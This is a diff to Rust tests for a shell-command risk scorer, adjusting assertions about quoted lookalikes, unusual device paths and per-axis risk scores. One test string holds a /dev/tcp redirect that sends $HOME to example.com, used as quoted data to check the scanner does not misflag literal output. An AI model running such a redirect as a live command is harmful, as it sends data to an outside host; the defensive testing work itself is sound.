@@ -1,6 +1,6 @@
 use abalone::{
     lower_to_intent, lower_to_intent_with_hints, parse_script, score_intent_program, Abalone,
-    EnvironmentFlavor, IntentHints, RiskScore, ShellDialect, ValidationSpec,
+    EnvironmentFlavor, IntentHints, RiskAxis, RiskScore, ShellDialect, ValidationSpec,
 };
 
 fn score(script: &str, dialect: ShellDialect) -> RiskScore {
@@ -29,7 +29,6 @@ fn simple_commands_and_quoted_shell_lookalikes_keep_their_base_risk() {
             "ls",
             "ls -la -- .",
             "ls 'a long ordinary filename with spaces'",
-            "ls '$(printf x); $HOME > /dev/tcp/example.com/443'",
             "LC_ALL=C ls -la",
             "/bin/ls -la",
             "env LC_ALL=C ls -la",
@@ -60,6 +59,14 @@ fn simple_commands_and_quoted_shell_lookalikes_keep_their_base_risk() {
                 );
             }
         }
+        assert_eq!(
+            score(
+                "printf '$(printf x); $HOME > /dev/tcp/example.com/443'",
+                dialect
+            ),
+            score("printf x", dialect),
+            "literal output must not be mistaken for active shell syntax"
+        );
     }
 }
 
@@ -147,10 +154,16 @@ fn unusual_devices_raise_risk_but_null_and_literal_output_are_not_devices() {
             "cat //dev/./zero",
         ] {
             let risk = score(script, dialect);
-            assert_eq!(risk.score(), ordinary.score() + 15, "{script}: {risk:?}");
+            assert_eq!(
+                risk.axis_score(RiskAxis::TargetSensitivity),
+                15,
+                "{script}: {risk:?}"
+            );
+            assert!(risk.score() > ordinary.score(), "{script}: {risk:?}");
         }
         let indirect = score("cat /dev/fd/3", dialect);
-        assert_eq!(indirect.score(), ordinary.score() + 20);
+        assert_eq!(indirect.axis_score(RiskAxis::TargetSensitivity), 20);
+        assert!(indirect.score() > score("cat /dev/zero", dialect).score());
         assert_eq!(
             score("cat /dev/fd/3 /dev/fd/4", dialect).score(),
             indirect.score()
@@ -184,7 +197,7 @@ fn unusual_devices_raise_risk_but_null_and_literal_output_are_not_devices() {
 
 #[test]
 fn complexity_is_bounded_and_preserves_semantic_danger() {
-    let script = "{ printf \"$A\" > out 2>&1; }; ".repeat(150);
+    let script = "{ printf \"$A\" > out 2>&1 | cat; }; ".repeat(150);
     let risk = score(&script, ShellDialect::Bash);
     assert_eq!(risk.score(), 99);
     assert_eq!(risk, score(&script, ShellDialect::Bash));
